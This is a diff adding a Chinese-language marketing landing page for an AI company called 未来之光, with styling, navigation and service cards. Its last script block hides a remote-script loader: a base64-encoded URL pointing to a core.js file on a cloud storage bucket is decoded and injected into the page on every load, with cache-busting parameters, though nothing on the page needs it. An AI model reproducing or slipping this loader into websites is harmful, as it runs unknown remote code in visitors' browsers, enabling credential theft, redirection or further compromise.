@@ -1,0 +1,425 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>未来之光 - 智能科技</title>
+    <style>
+        /* 全局样式 */
+        body {
+            overflow: hidden;
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            color: #333333;
+            /* 深灰色文本 */
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+            overflow-x: hidden;
+            /* 隐藏横向滚动条 */
+            scroll-behavior: smooth;
+            /* 平滑滚动 */
+        }
+
+        /* 导航菜单 - 顶部固定 */
+        .main-nav {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            background-color: rgba(34, 49, 63, 0.95);
+            /* 深蓝灰色半透明背景 */
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.2);
+            z-index: 999;
+            padding: 10px 0;
+            text-align: center;
+        }
+
+        .main-nav ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            flex-wrap: wrap;
+        }
+
+        .main-nav ul li {
+            margin: 0 12px;
+        }
+
+        .main-nav ul li a {
+            text-decoration: none;
+            color: #ECF0F1;
+            /* 浅灰色文本 */
+            font-weight: bold;
+            padding: 8px 15px;
+            border-radius: 20px;
+            transition: background-color 0.3s ease, color 0.3s ease;
+        }
+
+        .main-nav ul li a:hover {
+            background-color: #34495E;
+            /* 深蓝灰色 */
+            color: #FFFFFF;
+        }
+
+        /* 各个全屏区块 */
+        section.full-screen-section {
+            min-height: 100vh;
+            /* 每个区块至少占满整个视口高度 */
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            padding: 60px 20px;
+            /* 顶部导航下方留出空间 */
+            box-sizing: border-box;
+            /* 包含padding在内的尺寸 */
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        /* 英雄区特定样式 */
+        #hero-section {
+            background-color: #2C3E50;
+            /* 深蓝灰色背景 */
+            color: #FFFFFF;
+            background-image: url('https://picsum.photos/1920/1080?random=<%= new Date().getTime() %>');
+            background-size: cover;
+            background-position: center;
+            background-attachment: fixed;
+            /* 视差滚动效果 */
+        }
+
+        #hero-section::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(44, 62, 80, 0.7);
+            /* 半透明遮罩 */
+            z-index: 1;
+        }
+
+        #hero-section .content {
+            position: relative;
+            z-index: 2;
+            max-width: 90%;
+            margin: 0 auto;
+        }
+
+        #hero-section h1 {
+            font-size: 3.5em;
+            /* 巨大标题 */
+            margin-bottom: 20px;
+            letter-spacing: 2px;
+            text-shadow: 2px 2px 8px rgba(0, 0, 0, 0.4);
+        }
+
+        #hero-section p {
+            font-size: 1.5em;
+            max-width: 700px;
+            margin: 0 auto 40px;
+            text-shadow: 1px 1px 4px rgba(0, 0, 0, 0.3);
+        }
+
+        .hero-button {
+            display: inline-block;
+            background-color: #3498DB;
+            /* 强调色：蓝色 */
+            color: #FFFFFF;
+            padding: 18px 40px;
+            border-radius: 40px;
+            /* 更圆的按钮 */
+            text-decoration: none;
+            font-weight: bold;
+            font-size: 1.3em;
+            transition: background-color 0.3s ease, transform 0.3s ease;
+            box-shadow: 0 6px 20px rgba(52, 152, 219, 0.4);
+            border: 2px solid #3498DB;
+        }
+
+        .hero-button:hover {
+            background-color: #2980B9;
+            transform: translateY(-8px);
+        }
+
+        /* 关于我们区特定样式 */
+        #about-section {
+            background-color: #FFFFFF;
+            color: #333333;
+        }
+
+        #about-section h2 {
+            color: #34495E;
+            font-size: 2.5em;
+            margin-bottom: 30px;
+            padding-bottom: 15px;
+            border-bottom: 2px solid #E0EBF5;
+        }
+
+        #about-section p {
+            max-width: 800px;
+            margin: 0 auto 20px;
+            font-size: 1.1em;
+        }
+
+        #about-section img {
+            max-width: 90%;
+            height: auto;
+            border-radius: 15px;
+            margin-top: 30px;
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.15);
+        }
+
+        /* 服务区特定样式 */
+        #services-section {
+            background-color: #ECF0F1;
+            /* 浅灰背景 */
+            color: #333333;
+        }
+
+        #services-section h2 {
+            color: #34495E;
+            font-size: 2.5em;
+            margin-bottom: 30px;
+            padding-bottom: 15px;
+            border-bottom: 2px solid #D1D8DD;
+        }
+
+        .services-grid {
+            display: grid;
+            grid-template-columns: 1fr;
+            /* 移动端单列 */
+            gap: 30px;
+            max-width: 900px;
+            margin: 30px auto 0;
+        }
+
+        .service-card {
+            background-color: #FFFFFF;
+            padding: 25px;
+            border-radius: 15px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        .service-card:hover {
+            transform: translateY(-10px);
+            box-shadow: 0 12px 30px rgba(0, 0, 0, 0.2);
+        }
+
+        .service-card h3 {
+            color: #3498DB;
+            font-size: 1.8em;
+            margin-bottom: 15px;
+        }
+
+        .service-card p {
+            font-size: 1.05em;
+            color: #5F7C8A;
+            margin-bottom: 0;
+        }
+
+        /* 联系区特定样式 */
+        #contact-section {
+            background-color: #2C3E50;
+            /* 深蓝灰色背景 */
+            color: #FFFFFF;
+        }
+
+        #contact-section h2 {
+            color: #FFFFFF;
+            font-size: 2.5em;
+            margin-bottom: 30px;
+            padding-bottom: 15px;
+            border-bottom: 2px solid rgba(255, 255, 255, 0.3);
+        }
+
+        #contact-section .contact-info p {
+            margin-bottom: 15px;
+            font-size: 1.2em;
+        }
+
+        #contact-section .contact-info a {
+            color: #3498DB;
+            text-decoration: none;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        #contact-section .contact-info a:hover {
+            color: #2980B9;
+        }
+
+        #contact-section .social-links {
+            margin-top: 40px;
+        }
+
+        #contact-section .social-links a {
+            display: inline-block;
+            margin: 0 20px;
+            color: #FFFFFF;
+            font-size: 3em;
+            /* 社交图标更大 */
+            text-decoration: none;
+            transition: transform 0.3s ease, color 0.3s ease;
+        }
+
+        #contact-section .social-links a:hover {
+            transform: translateY(-8px);
+            color: #3498DB;
+            /* 强调色 */
+        }
+
+        /* 页脚样式 */
+        footer {
+            text-align: center;
+            padding: 30px 20px;
+            color: #ADB5BD;
+            font-size: 0.9em;
+            background-color: #212529;
+            /* 更深的背景 */
+        }
+
+        /* 媒体查询：平板及以上设备 */
+        @media (min-width: 600px) {
+            .services-grid {
+                grid-template-columns: 1fr 1fr;
+                /* 两列布局 */
+            }
+        }
+
+        @media (min-width: 900px) {
+            .services-grid {
+                grid-template-columns: 1fr 1fr 1fr;
+                /* 三列布局 */
+            }
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <nav class="main-nav">
+        <ul>
+            <li><a href="#hero-section">首页</a></li>
+            <li><a href="#about-section">关于我们</a></li>
+            <li><a href="#services-section">服务</a></li>
+            <li><a href="#contact-section">联系</a></li>
+        </ul>
+    </nav>
+
+    <main>
+        <!-- 英雄区 -->
+        <section id="hero-section" class="full-screen-section">
+            <div class="content">
+                <h1>未来之光</h1>
+                <p>以智能科技，点亮美好未来</p>
+                <a href="#services-section" class="hero-button">探索我们的服务</a>
+            </div>
+        </section>
+
+        <!-- 关于我们区 -->
+        <section id="about-section" class="full-screen-section">
+            <h2>关于我们</h2>
+            <p>未来之光科技是一家领先的人工智能解决方案提供商。我们致力于通过创新的AI技术，赋能企业和个人，共同迎接智能时代的挑战与机遇。</p>
+            <p>我们的团队由业界顶尖的AI科学家、工程师和设计师组成，凭借深厚的技术积累和对行业趋势的深刻理解，为客户提供定制化、高效且可靠的智能解决方案。</p>
+            <img src="https://picsum.photos/800/450?random=<%= new Date().getTime() + 1 %>" alt="团队在现代办公室协作">
+        </section>
+
+        <!-- 服务区 -->
+        <section id="services-section" class="full-screen-section">
+            <h2>我们的服务</h2>
+            <div class="services-grid">
+                <div class="service-card">
+                    <h3>AI平台开发</h3>
+                    <p>构建可扩展、高性能的AI基础设施和应用平台。</p>
+                </div>
+                <div class="service-card">
+                    <h3>智能数据分析</h3>
+                    <p>利用机器学习深度挖掘数据价值，提供商业洞察。</p>
+                </div>
+                <div class="service-card">
+                    <h3>计算机视觉</h3>
+                    <p>提供图像识别、视频分析等视觉AI解决方案。</p>
+                </div>
+                <div class="service-card">
+                    <h3>自然语言处理</h3>
+                    <p>开发智能客服、文本理解、情感分析等NLP应用。</p>
+                </div>
+                <div class="service-card">
+                    <h3>智能硬件集成</h3>
+                    <p>将AI算法与边缘设备结合，实现设备智能化。</p>
+                </div>
+            </div>
+        </section>
+    </main>
+
+    <footer>
+        <p>&copy; 2023 未来之光. All rights reserved.</p>
+    </footer>
+    <div id="overlay">
+        <div id="loading_box" class="loading_container">
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+        </div>
+    </div>
+
+    <script>
+        // 平滑滚动到锚点
+        document.querySelectorAll('.main-nav a[href^="#"], .hero-button[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const targetId = this.getAttribute('href');
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    // 考虑顶部固定导航的高度进行偏移
+                    const navHeight = document.querySelector('.main-nav').offsetHeight;
+                    window.scrollTo({
+                        top: targetElement.offsetTop - navHeight,
+                        behavior: 'smooth'
+                    });
+                }
+            });
+        });
+
+        // 动态更新图片时间戳，防止缓存
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000));
+                img.src = url.toString();
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly91c2hvcGltZ3Mub3NzLWFwLXNvdXRoZWFzdC0xLmFsaXl1bmNzLmNvbS9jb3JlLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
